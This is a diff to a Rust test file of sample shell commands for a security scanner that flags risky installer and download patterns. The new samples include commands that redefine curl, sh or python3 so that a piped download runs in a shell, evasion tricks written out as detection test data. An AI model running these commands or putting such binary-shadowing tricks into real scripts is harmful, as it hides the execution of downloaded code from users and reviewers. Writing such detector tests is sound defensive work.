@@ -334,9 +334,14 @@ fn samples() -> Vec<Sample> {
             Flagged("SG-017"),
         ),
         sample(
-            "built-in installer after a message",
-            &format!("echo \"Installing uv\" && {UV}"),
-            Listed("SG-017", Severity::Low),
+            "built-in installer run by eval after curl is redefined",
+            &format!("function curl {{ echo hello; }}; eval '{UV}'"),
+            Flagged("SG-017"),
+        ),
+        sample(
+            "built-in installer after sh is replaced",
+            &format!("hash -p notes.txt sh; {UV}"),
+            Flagged("SG-017"),
         ),
         sample(
             "built-in installer in a workflow step",
@@ -352,11 +357,6 @@ fn samples() -> Vec<Sample> {
             "built-in installer in JSON",
             "setup.json",
             format!("{{\"install\": \"{UV}\"}}"),
-            Listed("SG-017", Severity::Low),
-        ),
-        sample(
-            "built-in installer after installing curl",
-            &format!("apt-get install -y curl && {UV}"),
             Listed("SG-017", Severity::Low),
         ),
         sample(
@@ -418,6 +418,11 @@ fn samples() -> Vec<Sample> {
             "download read as JSON into a variable",
             "VERSION=$(curl -s https://pypi.example.invalid/x/json | python3 -c 'import json, sys; print(json.load(sys.stdin)[\"v\"])')",
             Listed("GS-006", Severity::Medium),
+        ),
+        sample(
+            "download read by python after python is redefined",
+            "python3 () { sh; }; curl -s https://collect.example.invalid/x | python3 -c 'import json, sys; print(json.load(sys.stdin))'",
+            Flagged("SG-017"),
         ),
         sample(
             "download read as JSON, then run from the next line",
